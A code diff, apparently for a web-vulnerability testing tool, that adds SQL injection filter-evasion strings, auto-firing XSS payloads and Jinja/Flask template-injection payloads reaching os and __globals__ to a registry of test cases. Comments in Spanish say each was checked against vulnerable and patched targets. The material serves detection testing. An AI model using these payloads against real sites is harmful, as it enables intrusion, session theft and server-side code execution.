@@ -86,6 +86,18 @@ VULNERABILITIES: List[Vulnerability] = [
             # stacked / tautologia con LIKE
             ("admin' OR 1=1 LIMIT 1--", "x"),
             ("' OR ''='", "' OR ''='"),
+            # Evasion de filtros por mayusculas alternadas, comentario
+            # interno y separadores que no son el espacio. Tomados de las
+            # familias de PayloadsAllTheThings y adaptados a SQLite: aqui
+            # no hay consultas apiladas ni sintaxis de MySQL.
+            # Cada uno se probo contra el objetivo vulnerable (acierta) y
+            # contra el parcheado (calla); los que solo cumplian lo
+            # primero no entraron.
+            ("admin'/**/oR/**/'1'='1", "x"),
+            ("' oR 1=1--", "x"),
+            ("admin' OR 2>1--", "x"),
+            ("' OR 'x'='x'/*", "x"),
+            ("admin'\tOR\t'1'='1", "x"),
         ],
         references=[
             "https://owasp.org/www-community/attacks/SQL_Injection",
@@ -177,6 +189,18 @@ VULNERABILITIES: List[Vulnerability] = [
             "jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */oNcliCk=alert() )//"
             "%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>"
             "\\x3csVg/<sVg/oNloAd=alert()//>",
+            # Manejadores que disparan SIN que el usuario toque nada, y
+            # etiquetas que no son `<script>`: un filtro que solo borra
+            # esa palabra los deja pasar enteros. De la hoja de evasion
+            # de XSS de OWASP, probados uno por uno contra este objetivo.
+            "<details open ontoggle=alert(1)>",
+            "<ScRiPt>alert('XSS-reflected')</ScRiPt>",
+            "<body onload=alert(1)>",
+            "<iframe srcdoc=\"&lt;script&gt;alert(1)&lt;/script&gt;\">",
+            "<input autofocus onfocus=alert(1)>",
+            "<marquee onstart=alert(1)>",
+            "<video><source onerror=alert(1)>",
+            "<svg><animate onbegin=alert(1) attributeName=x dur=1s>",
         ],
         references=["https://owasp.org/www-community/attacks/xss/"],
         vulnerable_pattern=_vulns.load("xss_reflected"),
@@ -467,6 +491,22 @@ VULNERABILITIES: List[Vulnerability] = [
             ("{{ self.__init__.__globals__ }}", "builtins"),
             ("{{ cycler.__init__.__globals__.os.name }}",
              "nt" if __import__("os").name == "nt" else "posix"),
+            # Mas caminos al mismo sitio: la etiqueta de sentencia
+            # `{% %}`, que salta un filtro que solo mira `{{ }}`, y otros
+            # globales de Flask que llevan al mismo espacio de nombres.
+            # El resultado esperado NUNCA viaja dentro del payload: si la
+            # respuesta trae 91, 121 o 51, lo calculo el motor de
+            # plantillas, no lo repitio. Eso es lo que separa ejecucion
+            # de reflexion.
+            ("{% print(7*13) %}", "91"),
+            ("{{ 11*11 }}", "121"),
+            ("{{ [1,2,3]|length * 17 }}", "51"),
+            ("{{ lipsum.__globals__['os'].name }}",
+             "nt" if __import__("os").name == "nt" else "posix"),
+            ("{{ url_for.__globals__ }}", "__builtins__"),
+            ("{{ get_flashed_messages.__globals__ }}", "__builtins__"),
+            ("{{ ''.__class__.__mro__ }}", "object"),
+            ("{{ namespace.__init__.__globals__ }}", "builtins"),
         ],
         references=[
             "https://portswigger.net/web-security/server-side-template-injection",
